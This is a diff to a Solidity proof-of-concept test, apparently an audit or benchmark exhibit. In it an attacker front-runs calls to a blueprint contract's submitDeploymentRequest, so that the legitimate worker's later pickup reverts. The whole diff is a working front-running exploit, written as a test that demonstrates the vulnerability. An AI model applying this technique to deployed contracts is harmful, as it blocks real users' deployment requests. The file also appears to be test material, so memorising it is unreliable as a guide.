@@ -3,42 +3,42 @@ pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
 
 contract Exploit_446_L09_r1 is ExhibitHarness {
-    address constant USER = address(0xCAFE);
-    address constant WORKER = address(0xBEEF);
-    address constant ATTACKER = address(0xBAD);
-
-    function _createIssued(bytes32 pid) private returns (bytes32 req) {
-        vm.prank(USER);
-        req = blueprint.createProjectIDAndDeploymentRequest(pid, "proposal", "https://server");
-    }
+    address internal victim = address(0xBEEF01);
+    address internal attacker = address(0xA77AC4);
+    address internal worker = address(0xCAFE02);
 
     function exploit() internal override {
         _impact("token_decimals", 18);
         _impact("cond_front_run", 1);
+        _victim(victim);
+        _attacker(attacker);
 
-        bytes32 pidA = bytes32(uint256(0xA1));
-        bytes32 pidB = bytes32(uint256(0xB2));
-        bytes32 reqA = _createIssued(pidA);
-        bytes32 reqB = _createIssued(pidB);
-
-        vm.prank(WORKER);
-        bool okBefore = _probe(
-            "workerPickup",
-            address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pidA, reqA)
+        // Request A: legitimate worker pickup succeeds before attack
+        (bytes32 pidA, bytes32 reqA) = _createMinimalRequest(bytes32(uint256(0xA1)));
+        bytes memory dataA = abi.encodeWithSignature(
+            "submitDeploymentRequest(bytes32,bytes32)", pidA, reqA
         );
-        assertTrue(okBefore, "legit worker could not pick up before attack");
+        vm.prank(worker);
+        bool okBefore = _probe("workerPickup", address(blueprint), dataA);
+        assertTrue(okBefore, "legit pickup before attack failed");
 
-        vm.prank(ATTACKER);
-        bool picked = blueprint.submitDeploymentRequest(pidB, reqB);
-        assertTrue(picked, "attacker pickup failed");
+        // Request B: attacker front-runs pickup of a fresh minimal request
+        (bytes32 pidB, bytes32 reqB) = _createMinimalRequest(bytes32(uint256(0xB2)));
+        vm.prank(attacker);
+        blueprint.submitDeploymentRequest(pidB, reqB);
 
-        vm.prank(WORKER);
-        bool okAfter = _probe(
-            "workerPickup",
-            address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pidB, reqB)
+        // Fresh legitimate pickup of request B must now revert
+        bytes memory dataB = abi.encodeWithSignature(
+            "submitDeploymentRequest(bytes32,bytes32)", pidB, reqB
         );
-        assertFalse(okAfter, "legit worker still able to pick up after attacker");
+        vm.prank(worker);
+        bool okAfter = _probe("workerPickup", address(blueprint), dataB);
+        assertFalse(okAfter, "worker still able to pick up after attacker");
+    }
+
+    function _createMinimalRequest(bytes32 pid) internal returns (bytes32, bytes32) {
+        vm.prank(victim);
+        bytes32 req = blueprint.createProjectIDAndDeploymentRequest(pid, "a", "b");
+        return (pid, req);
     }
 }
